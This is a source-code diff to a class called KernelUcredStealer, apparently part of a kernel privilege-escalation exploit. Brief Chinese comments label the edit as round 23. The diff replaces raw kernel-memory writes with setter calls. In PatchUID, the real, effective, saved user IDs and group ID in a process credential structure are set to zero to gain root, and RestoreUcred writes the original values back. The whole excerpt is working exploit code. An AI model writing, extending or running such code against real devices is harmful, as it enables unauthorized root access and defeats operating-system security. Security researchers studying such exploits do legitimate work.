@@ -205,10 +205,10 @@ void KernelUcredStealer::RestoreUcred(kernel::IKernelMemory* km, uint64_t ucred,
     if (use_accessor_) {
         kernel::KernelStructAccessor acc(km, offsets);
         bool ok = true;
-        ok = acc.WriteU32(ucred, offsets->UcredUID(), orig_uid_) && ok;
-        ok = acc.WriteU32(ucred, offsets->UcredRUID(), orig_ruid_) && ok;
-        ok = acc.WriteU32(ucred, offsets->UcredSVUID(), orig_svuid_) && ok;
-        ok = acc.WriteU32(ucred, offsets->UcredGID(), orig_gid_) && ok;
+        ok = acc.SetUcredUID(ucred, orig_uid_) && ok;      // 第 23 轮：统一走 setter
+        ok = acc.SetUcredRUID(ucred, orig_ruid_) && ok;
+        ok = acc.SetUcredSVUID(ucred, orig_svuid_) && ok;
+        ok = acc.SetUcredGID(ucred, orig_gid_) && ok;
         printf(ok ? "[+] ucred restored (accessor)\n"
                   : "[-] ucred restore incomplete (accessor: offset unresolved)\n");
         return;
@@ -230,8 +230,8 @@ void KernelUcredStealer::PatchUID(kernel::IKernelMemory* km,
         kernel::KernelStructAccessor acc(km, offsets);
         bool ok = true;
         ok = acc.SetUcredUID(ucred, 0) && ok;   // cr_uid = 0
-        ok = acc.WriteU32(ucred, offsets->UcredRUID(), 0) && ok;
-        ok = acc.WriteU32(ucred, offsets->UcredSVUID(), 0) && ok;
+        ok = acc.SetUcredRUID(ucred, 0) && ok;  // 第 23 轮：cr_ruid = 0（原为 acc.WriteU32 + 外取 UcredRUID）
+        ok = acc.SetUcredSVUID(ucred, 0) && ok; // 第 23 轮：cr_svuid = 0（原为 acc.WriteU32 + 外取 UcredSVUID）
         ok = acc.SetUcredGID(ucred, 0) && ok;   // cr_gid = 0
         printf(ok ? "[+] UID/GID patched to 0 (accessor)\n"
                   : "[-] UID/GID patch incomplete (accessor: offset unresolved)\n");
